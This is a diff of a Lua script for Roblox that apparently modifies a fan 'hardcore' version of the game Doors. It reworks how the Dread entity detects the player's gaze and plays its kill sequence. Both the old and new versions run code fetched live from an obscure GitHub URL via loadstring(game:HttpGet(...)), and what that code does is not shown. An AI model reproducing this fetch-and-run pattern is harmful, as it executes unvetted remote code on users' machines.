@@ -4190,14 +4190,12 @@ spawn(function()
     end
     HardcoreSpawnFrostbite = getgenv2
     getgenv2()
-        end)
-    
+        end) 
 function dread()
     local Players = game:GetService("Players")
     local ReplicatedStorage = game:GetService("ReplicatedStorage")
     local TweenService = game:GetService("TweenService")
     local Lighting = game:GetService("Lighting")
-    local SoundService = game:GetService("SoundService")
     local LocalPlayer = Players.LocalPlayer
 
     local ambience = Lighting:FindFirstChild("Ambience_Dread")
@@ -4208,70 +4206,54 @@ function dread()
         ambience.Parent = Lighting
     end
 
-    -- Check if the camera is looking at any visible part of Dread.
+    -- NEW CAMERA DETECTION
     local function isLookingAtDread(dreadModel)
         local camera = workspace.CurrentCamera
-        local character = LocalPlayer.Character
 
-        if not camera or not character or not dreadModel.Parent then
+        if not camera or not dreadModel or not dreadModel.Parent then
             return false
         end
 
-        local params = RaycastParams.new()
-        params.FilterType = Enum.RaycastFilterType.Exclude
-        params.FilterDescendantsInstances = {character}
+        local rush = dreadModel:FindFirstChild("RushNew", true)
 
-        for _, part in ipairs(dreadModel:GetDescendants()) do
-            if part:IsA("BasePart") and part.Transparency < 1 then
-                local half = part.Size / 2
+        if not rush or not rush:IsA("BasePart") then
+            return false
+        end
 
-                local points = {
-                    Vector3.zero,
-                    Vector3.new(half.X, half.Y, half.Z),
-                    Vector3.new(-half.X, half.Y, half.Z),
-                    Vector3.new(half.X, -half.Y, half.Z),
-                    Vector3.new(-half.X, -half.Y, half.Z),
-                    Vector3.new(half.X, half.Y, -half.Z),
-                    Vector3.new(-half.X, half.Y, -half.Z),
-                    Vector3.new(half.X, -half.Y, -half.Z),
-                    Vector3.new(-half.X, -half.Y, -half.Z)
-                }
+        local vec, found = camera:WorldToViewportPoint(rush.Position)
+        local onScreen = found and vec.Z > 0
 
-                for _, offset in ipairs(points) do
-                    local target = part.CFrame:PointToWorldSpace(offset)
-                    local direction = target - camera.CFrame.Position
+        if not onScreen then
+            return false
+        end
 
-                    if direction.Magnitude > 0 then
-                        local dot = camera.CFrame.LookVector:Dot(direction.Unit)
+        local raycastParams = RaycastParams.new()
+        raycastParams.FilterDescendantsInstances = {dreadModel}
+        raycastParams.FilterType = Enum.RaycastFilterType.Exclude
 
-                        if dot >= 0.80 then
-                            local screenPoint, onScreen =
-                                camera:WorldToViewportPoint(target)
+        local rayOrigin = camera.CFrame.Position
+        local rayDirection = rush.Position - rayOrigin
 
-                            if onScreen and screenPoint.Z > 0 then
-                                local result = workspace:Raycast(
-                                    camera.CFrame.Position,
-                                    direction,
-                                    params
-                                )
+        local result = workspace:Raycast(
+            rayOrigin,
+            rayDirection,
+            raycastParams
+        )
 
-                                -- A nil result is allowed: Dread's parts
-                                -- may have CanQuery disabled.
-                                if not result
-                                    or result.Instance:IsDescendantOf(dreadModel) then
-                                    return true
-                                end
-                            end
-                        end
-                    end
-                end
-            end
+        local character = LocalPlayer.Character
+
+        if not result then
+            return true
+        end
+
+        if character and result.Instance:IsDescendantOf(character) then
+            return true
         end
 
         return false
     end
 
-    -- Camera shaker.
+    -- Original camera shaker
     local module = require(ReplicatedStorage.CameraShaker)
 
     local shaker = module.new(
@@ -4290,7 +4272,7 @@ function dread()
     shaker:Start()
     shaker:ShakeOnce(2, 10, 1, 1)
 
-    -- Spawn Dread.
+    -- Original Dread clone
     local dreadModel = str4:Clone()
     dreadModel.Parent = workspace
 
@@ -4303,7 +4285,7 @@ function dread()
         return
     end
 
-    local rush = dreadModel:FindFirstChild("RushNew", true)
+    local rush = dreadModel:FindFirstChild("RushNew")
 
     if not rush or not rush:IsA("BasePart") then
         dreadModel:Destroy()
@@ -4311,12 +4293,13 @@ function dread()
         return
     end
 
-    -- Find spawn node.
+    -- Original spawn-node behavior
     local nodes = currentRoom:FindFirstChild("Nodes")
+    local nodeNumber = 0
     local spawnNode
 
     if nodes then
-        local nodeNumber = math.floor(#nodes:GetChildren() / 2)
+        nodeNumber = math.floor(#nodes:GetChildren() / 2)
 
         if nodeNumber > 0 then
             spawnNode = nodes:FindFirstChild(tostring(nodeNumber))
@@ -4337,7 +4320,7 @@ function dread()
 
     rush.CFrame = spawnNode.CFrame + Vector3.new(0, 6, 0)
 
-    -- Dread ambience.
+    -- Original ambience
     ambience.Enabled = true
     ambience.Brightness = 0
     ambience.Contrast = 0
@@ -4356,158 +4339,127 @@ function dread()
     local killed = false
     local lookStarted = nil
 
-    print("[Hardcore Dread] Detection started")
-
-    -- Look detection.
+    -- Detection loop: one continuous second
     task.spawn(function()
         while dreadModel.Parent and not killed do
             if isLookingAtDread(dreadModel) then
                 if not lookStarted then
                     lookStarted = os.clock()
-                    print("[Hardcore Dread] Player is looking")
                 end
 
-                if os.clock() - lookStarted >= 1.5 then
+                if os.clock() - lookStarted >= 1 then
                     killed = true
-                    print("[Hardcore Dread] Looked for 1 second. Killing player.")
+                    ambience.Enabled = false
+
+                    local mainGame = require(
+                        LocalPlayer.PlayerGui.MainUI.Initiator.Main_Game
+                    )
+
+                    mainGame.stopcam = true
+
+                    local camera = workspace.CurrentCamera
+
+                    if camera then
+                        local oldCFrame = camera.CFrame
+                        camera.CameraType = Enum.CameraType.Scriptable
+
+                        local cameraTween = TweenService:Create(
+                            camera,
+                            TweenInfo.new(
+                                0.2,
+                                Enum.EasingStyle.Sine,
+                                Enum.EasingDirection.In
+                            ),
+                            {
+                                CFrame = CFrame.lookAt(
+                                    oldCFrame.Position,
+                                    rush.Position
+                                )
+                            }
+                        )
+
+                        cameraTween:Play()
+                        task.wait(0.15)
+
+                        -- Original Dread kill sound
+                        local clone = instance5 and instance5:Clone()
+
+                        if clone and clone.SoundId ~= "" then
+                            clone.Name = "RIPOFFYOURSKIN"
+                            clone.Parent = game:GetService("SoundService")
+                            clone:Play()
+
+                            clone.Ended:Connect(function()
+                                clone:Destroy()
+                            end)
+                        else
+                            warn("[Hardcore] Dread kill sound unavailable")
+                        end
+
+                        cameraTween:Pause()
+                    end
+
+                    -- Original particle freeze
+                    for _, descendant in ipairs(workspace:GetDescendants()) do
+                        if descendant:IsA("ParticleEmitter") then
+                            descendant.TimeScale = 0
+                        end
+                    end
+
+                    task.wait(2)
+
+                    local mainColor = Lighting:FindFirstChild("MainColorCorrection")
+
+                    if mainColor then
+                        mainColor.Brightness = -1
+                        mainColor.Contrast = -4
+                        mainColor.Saturation = -1
+                    end
+
+                    for _, descendant in ipairs(dreadModel:GetDescendants()) do
+                        if descendant.Name == "PointLight" then
+                            descendant:Destroy()
+                        end
+                    end
+
+                    shaker:ShakeOnce(10, 100, 0.1, 1)
+
+                    task.wait(1)
+
+                    mainGame.stopcam = false
+                    mainGame.freemouse = false
+
+                    task.wait(0.4)
+
+                    pcall(function()
+                        loadstring(game:HttpGet(
+                            "https://raw.githubusercontent.com/XAtomMaster339871/dkrsoilcfrkjghfhgrthngnrtuyghrtuhngur/main/erfz",
+                            true
+                        ))()
+                    end)
+
+                    firesignal(
+                        ReplicatedStorage.RemotesFolder.DeathHint.OnClientEvent,
+                        {
+                            "You died to Dread...",
+                            "Its presence is summoned when the clock hits 12...",
+                            "Do not observe it! You may lose your sanity!",
+                        },
+                        "Blue"
+                    )
 
                     break
                 end
             else
+                -- Looking away resets the timer
                 lookStarted = nil
             end
 
             task.wait(0.05)
         end
-
-        if not killed then
-            return
-        end
-
-        -- Start death sequence. Errors in optional effects won't
-        -- prevent the death hint from being attempted.
-        ambience.Enabled = false
-
-        local mainGame
-
-        pcall(function()
-            mainGame = require(
-                LocalPlayer.PlayerGui.MainUI.Initiator.Main_Game
-            )
-            mainGame.stopcam = true
-        end)
-
-        local camera = workspace.CurrentCamera
-        local cameraTween
-
-        if camera then
-            pcall(function()
-                local oldCFrame = camera.CFrame
-                camera.CameraType = Enum.CameraType.Scriptable
-
-                cameraTween = TweenService:Create(
-                    camera,
-                    TweenInfo.new(
-                        0.2,
-                        Enum.EasingStyle.Sine,
-                        Enum.EasingDirection.In
-                    ),
-                    {
-                        CFrame = CFrame.lookAt(
-                            oldCFrame.Position,
-                            rush.Position
-                        )
-                    }
-                )
-
-                cameraTween:Play()
-            end)
-        end
-
-        task.wait(0.15)
-
-        -- Original Dread sound.
-        pcall(function()
-            local clone = instance5:Clone()
-
-            if clone and clone.SoundId ~= "" then
-                clone.Name = "RIPOFFYOURSKIN"
-                clone.Parent = SoundService
-                clone:Play()
-
-                clone.Ended:Connect(function()
-                    clone:Destroy()
-                end)
-            end
-        end)
-
-        if cameraTween then
-            pcall(function()
-                cameraTween:Pause()
-            end)
-        end
-
-        pcall(function()
-            for _, descendant in ipairs(workspace:GetDescendants()) do
-                if descendant:IsA("ParticleEmitter") then
-                    descendant.TimeScale = 0
-                end
-            end
-        end)
-
-        task.wait(2)
-
-        pcall(function()
-            local mainColor = Lighting:FindFirstChild("MainColorCorrection")
-
-            if mainColor then
-                mainColor.Brightness = -1
-                mainColor.Contrast = -4
-                mainColor.Saturation = -1
-            end
-
-            for _, descendant in ipairs(dreadModel:GetDescendants()) do
-                if descendant.Name == "PointLight" then
-                    descendant:Destroy()
-                end
-            end
-
-            shaker:ShakeOnce(10, 100, 0.1, 1)
-        end)
-
-        task.wait(1)
-
-        pcall(function()
-            if mainGame then
-                mainGame.stopcam = false
-                mainGame.freemouse = false
-            end
-        end)
-
-        task.wait(0.4)
-
-        pcall(function()
-            loadstring(game:HttpGet(
-                "https://raw.githubusercontent.com/XAtomMaster339871/dkrsoilcfrkjghfhgrthngnrtuyghrtuhngur/main/erfz",
-                true
-            ))()
-        end)
-
-        -- Death hint.
-        pcall(function()
-            firesignal(
-                ReplicatedStorage.RemotesFolder.DeathHint.OnClientEvent,
-                {
-                    "You died to Dread...",
-                    "Its presence is summoned when the clock hits 12...",
-                    "Do not observe it! You may lose your sanity!"
-                },
-                "Blue"
-            )
-        end)
     end)
 
-    -- Original three-room cleanup.
+    -- Original three-room cleanup
     task.spawn(function()
         for i = 1, 3 do
             ReplicatedStorage.GameData.LatestRoom.Changed:Wait()
